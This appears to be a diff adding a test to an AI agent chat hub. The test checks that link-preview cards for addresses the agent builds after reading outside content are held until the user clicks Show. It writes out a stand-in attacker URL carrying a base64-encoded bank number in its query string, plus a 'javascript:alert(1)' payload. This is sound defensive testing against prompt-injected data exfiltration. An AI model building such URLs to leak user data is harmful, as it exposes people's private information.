@@ -517,6 +517,59 @@ describe("agents show images and maps", () => {
     }
   });
 
+  it("a link's card is read from its page only when the hub decided the link may go out; a held one waits for Show", async () => {
+    const pic = (token: string) => `https://pics.attacker.test/p.png?d=${token}`;
+    const card = (url: string) => json("GET", `/api/link-preview?url=${encodeURIComponent(url)}`);
+    const say = async (text: string) => {
+      const m = await json("POST", `/api/conversations/${conv}/messages`, { text });
+      return until(async () => {
+        const msgs: any[] = await json("GET", `/api/conversations/${conv}/messages`);
+        return msgs.slice(msgs.findIndex((x) => x.id === m.id) + 1).find((x) => x.role === "assistant" && x.status === "complete");
+      }, `reply to ${text}`);
+    };
+    // No network in tests: the page fetch answers here, and says what it was asked for.
+    const fetched: string[] = [];
+    const link = vi.spyOn(hub.media, "link").mockImplementation(async (raw: unknown) => {
+      fetched.push(String(raw));
+      return { url: String(raw), host: new URL(String(raw)).hostname, title: "A page", image: "https://cdn.example.net/og.png", icon: "https://cdn.example.net/fav.ico" };
+    });
+    const sid = hub.store.activeSession(conv, "assistant")!.id;
+    try {
+      // Before outside content: the agent's links are its own choice, and the card shows the page.
+      hub.store.updateSession(sid, { tainted: false });
+      await say("PICTURE l1nk");
+      expect(await card(pic("l1nk"))).toMatchObject({ title: "A page", image: "https://cdn.example.net/og.png" });
+      expect(fetched).toEqual([pic("l1nk")]);
+      // The page's own picture and icon load through the image proxy.
+      expect(hub.pictures.state("https://cdn.example.net/og.png")).toBe("shown");
+      expect(hub.pictures.state("https://cdn.example.net/fav.ico")).toBe("shown");
+
+      // After: an address the agent put together that could carry data is not fetched by resting the pointer on it.
+      hub.store.updateSession(sid, { tainted: true });
+      const secret = Buffer.from("iban KZ12 3456 7890").toString("base64").replace(/=+$/, "");
+      await say(`PICTURE ${secret}`);
+      expect(await card(pic(secret))).toEqual({ url: pic(secret), host: "pics.attacker.test", held: true });
+      expect(fetched).toEqual([pic("l1nk")]);
+      // Show lets it out.
+      expect(await json("POST", "/api/media/show", { url: pic(secret) })).toEqual({ ok: true });
+      expect(await card(pic(secret))).toMatchObject({ title: "A page" });
+      expect(fetched).toContain(pic(secret));
+
+      // A link the person wrote is theirs: its card is read.
+      const story = "https://news.example.org/2026/11/29/owls";
+      await say(`have you seen ${story}?`);
+      expect(await card(story)).toMatchObject({ title: "A page" });
+      // A link the hub never decided gets no fetch; a site that does not answer gets a card with just its name.
+      expect(await card("https://never.example.org/x")).toEqual({ url: "https://never.example.org/x", host: "never.example.org", held: true });
+      link.mockRejectedValueOnce(new Error("down"));
+      expect(await card(story)).toEqual({ url: story, host: "news.example.org" });
+      expect((await req("GET", `/api/link-preview?url=${encodeURIComponent("javascript:alert(1)")}`)).status).toBe(400);
+      expect((await req("GET", `/api/link-preview?url=${encodeURIComponent(story)}`, undefined, false)).status).toBe(401);
+    } finally {
+      link.mockRestore();
+    }
+  });
+
   it("a reply goes to the phone with a preview only of a link that carries nothing out", async () => {
     const pic = (token: string) => `https://pics.attacker.test/p.png?d=${token}`;
     /** Send words and wait for the reply the phone got for them. */
